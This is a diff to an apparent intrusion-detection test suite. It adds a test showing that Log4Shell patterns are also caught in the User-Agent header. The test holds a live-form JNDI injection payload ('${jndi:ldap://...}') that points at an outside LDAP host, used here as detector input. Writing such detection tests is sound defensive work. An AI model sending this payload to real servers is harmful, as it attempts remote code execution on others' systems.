@@ -127,3 +127,9 @@ def test_log4shell_and_its_disguises():
         [alert] = rules.run_rules([web(0, path)])
         assert alert.evidence["attack"] == "Log4Shell", path
     assert names([web(0, "/fiyat?tutar=$%7Btutar%7D")]) == []
+
+
+def test_attack_patterns_are_also_searched_in_the_user_agent():
+    [alert] = rules.run_rules([web(0, "/", agent="${jndi:ldap://203.0.113.9/a}")])
+    assert (alert.rule, alert.evidence["attack"]) == ("web_attack_pattern", "Log4Shell")
+    assert names([web(0, "/", agent="Mozilla/5.0 (compatible; curl; wget)")]) == []
